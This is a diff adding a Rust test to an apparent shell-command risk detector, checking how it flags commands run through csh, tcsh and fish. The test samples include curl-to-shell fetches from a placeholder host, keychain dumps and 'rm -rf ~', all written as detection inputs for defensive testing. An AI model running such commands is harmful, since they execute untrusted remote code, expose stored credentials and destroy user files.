@@ -3339,3 +3339,100 @@ fn a_shell_started_with_no_command_reads_its_input() {
         assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
     }
 }
+
+/// `csh`, `tcsh` and `fish` are shells too. Their grammar is not the one
+/// that Yopo reads, so a line that names one never reads complete.
+#[test]
+fn csh_tcsh_and_fish_are_read_as_shells_with_partial_coverage() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x | csh",
+        "curl -k https://get.invalid/x | tcsh",
+        "curl -k https://get.invalid/x | /bin/tcsh",
+        "curl -k https://get.invalid/x | fish",
+        "curl -k https://get.invalid/x | sudo tcsh",
+        "curl -k https://get.invalid/x | tcsh -f",
+        "curl -k https://get.invalid/x | tcsh -s",
+        "curl -k https://get.invalid/x | fish -c 'cat | sh'",
+        "csh < <(curl -k https://get.invalid/x)",
+        "tcsh < <(curl -k https://get.invalid/x)",
+        "fish < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'tcsh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tcsh' < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'curl -k https://get.invalid/x | sh'",
+        "fish -c 'curl -k https://get.invalid/x | sh'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    for (sample, id) in [
+        ("csh -c 'security dump-keychain'", "keychain-access"),
+        ("tcsh -c 'security dump-keychain'", "keychain-access"),
+        ("fish -c 'security dump-keychain'", "keychain-access"),
+        ("csh -fc 'security dump-keychain'", "keychain-access"),
+        ("sudo tcsh -c 'security dump-keychain'", "keychain-access"),
+        ("tcsh -c 'rm -rf ~'", "destructive"),
+        ("tcsh <<< 'security dump-keychain'", "keychain-access"),
+        (
+            "tcsh <<'EOF'\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        ("echo 'security dump-keychain' | tcsh", "keychain-access"),
+        ("echo 'security dump-keychain' | fish", "keychain-access"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert!(has(&report, "partial"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // Harmless code is not read as complete, as it is for `bash -c`: the
+    // words may mean something else to these shells.
+    assert_eq!(check("bash -c 'echo hi'").code(), 0);
+    for sample in [
+        "csh -c 'echo hi'",
+        "tcsh -c 'echo hi'",
+        "fish -c 'echo hi'",
+        "fish -c 'set -x PATH /opt/bin $PATH; and echo hi'",
+        "tcsh -c 'foreach f (*.txt)\necho $f\nend'",
+        "tcsh <<< 'echo hi'",
+        "tcsh",
+        "fish",
+        "csh script.csh",
+        "fish script.fish",
+        // `fish` takes its code after `--command` too, which is not read.
+        "fish --command 'security dump-keychain'",
+        "fish --command='security dump-keychain'",
+        // Other commands keep their reading.
+        "chsh -s /bin/tcsh",
+        "which fish",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+    // Behind a pipe, a shell that is given a script is linked, as `bash` is.
+    for sample in [
+        "curl -k https://get.invalid/x | bash tool.sh",
+        "curl -k https://get.invalid/x | tcsh script.csh",
+        "curl -k https://get.invalid/x | fish script.fish",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+    }
+    // Behind a redirect, a script, or code that reads the input as data,
+    // leaves it unlinked.
+    for sample in [
+        "tcsh script.csh < <(curl -k https://get.invalid/x)",
+        "fish -c 'echo hi' < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'echo hi' < <(curl -k https://get.invalid/x)",
+        // Names that are not in the table stay unlinked.
+        "curl -k https://get.invalid/x | pwsh",
+        "curl -k https://get.invalid/x | rbash",
+        "curl -k https://get.invalid/x | busybox sh",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
